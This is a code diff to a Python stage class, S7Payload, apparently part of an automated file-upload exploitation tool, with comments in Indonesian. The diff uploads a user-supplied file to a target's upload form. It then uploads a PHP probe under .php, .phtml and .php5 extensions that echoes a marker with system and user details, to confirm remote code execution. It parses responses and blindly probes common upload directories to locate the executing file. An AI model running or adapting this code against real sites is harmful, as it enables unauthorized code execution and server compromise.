@@ -25,14 +25,30 @@ class S7Payload(BaseStage):
         random_str = "".join(random.choices(string.ascii_lowercase + string.digits, k=6))
         marker_prefix = f"P-{random_str}-"
 
+        # A-3: Pisahkan file user asli dan file probe
         if ctx.local_file_path and os.path.exists(ctx.local_file_path):
-            filename = os.path.basename(ctx.local_file_path)
+            user_filename = os.path.basename(ctx.local_file_path)
             with open(ctx.local_file_path, "rb") as f:
                 user_content = f.read()
-            probe_append = f'\n<?php echo "\\n{marker_prefix}".(7*191)."-".php_uname("s")."-".get_current_user(); ?>'.encode('utf-8')
-            payload_content = user_content + probe_append
-            print(f"      -> Menyuntikkan marker ke file kustom: {filename}")
-            extensions = [""] 
+            
+            print(f"      -> Mengunggah file kustom ASLI (Tanpa marker): {user_filename}")
+            files_user = {field_name: (user_filename, user_content, "application/octet-stream")}
+            try:
+                res_user = ctx.client.post(action_url, files=files_user, data=data_fields, headers=ajax_headers)
+                ctx.http_statuses.append(res_user.status_code)
+                print(f"         [v] File kustom terkirim (Status: {res_user.status_code}).")
+                # N-10: Simpan attempt dengan konteks lengkap
+                ctx.attempts.append({
+                    "kind": "user", "filename": user_filename, "url": action_url, 
+                    "marker": "NONE", "status": res_user.status_code
+                })
+            except Exception as e:
+                print(f"         [!] Error upload file user: {e}")
+
+            # Siapkan probe untuk nentuin RCE
+            payload_content = f'<?php echo "{marker_prefix}".(7*191)."-".php_uname("s")."-".get_current_user(); ?>'.encode('utf-8')
+            filename = "probe"
+            extensions = [".php", ".phtml", ".php5"] # Ekstensi minimal buat probe
             ctypes = ["application/octet-stream"]
         else:
             payload_content = f'<?php echo "{marker_prefix}".(7*191)."-".php_uname("s")."-".get_current_user(); ?>'.encode('utf-8')
@@ -74,12 +90,16 @@ class S7Payload(BaseStage):
                 
                 try:
                     res = ctx.client.post(action_url, files=files, data=data_fields, headers=ajax_headers)
+                    ctx.http_statuses.append(res.status_code) # N-9: Rekam status
                     
-                    # B-1: Rekam status HTTP
-                    ctx.attempts.append({"status": res.status_code})
-                    
-                    match = re.search(r"['\"]?([a-zA-Z0-9_\-/\.]*" + re.escape(final_filename) + r")['\"]?", res.text)
                     file_url = None
+                    # (Hapus baris ctx.attempts.append di bawah ini kalau ada)
+                    
+                    # N-6: Jika server me-rename, jangan cari nama final_filename, cari file berekstensi PHP!
+                    if ctx.gates.get("G-B"):
+                        match = re.search(r"['\"]?([a-zA-Z0-9_\-/\.]+\.(?:php\d?|phtml|phar|inc))['\"]?", res.text)
+                    else:
+                        match = re.search(r"['\"]?([a-zA-Z0-9_\-/\.]*" + re.escape(final_filename) + r")['\"]?", res.text)
                     
                     if match:
                         file_path = match.group(1)
@@ -87,8 +107,13 @@ class S7Payload(BaseStage):
                             file_path = "/" + file_path
                         file_url = str(ctx.target.base_url).rstrip("/") + file_path if not file_path.startswith("http") else file_path
                     else:
-                        # Blind probing
-                        for d in ["/uploads/", "/files/", "/doc/", "/media/", "/images/", "/assets/"]:
+                        # Blind Probing
+                        from urllib.parse import urlparse
+                        parsed_action = urlparse(action_url)
+                        action_dir = "/".join(parsed_action.path.split("/")[:-1]) + "/"
+                        possible_dirs = [action_dir] + ["/uploads/", "/files/", "/doc/", "/media/", "/images/", "/assets/"]
+                        
+                        for d in possible_dirs:
                             test_url = str(ctx.target.base_url).rstrip("/") + d + final_filename
                             check = ctx.client.get(test_url)
                             if check.status_code == 200 and (marker_prefix in check.text or "FILE-KUSTOM" in check.text):
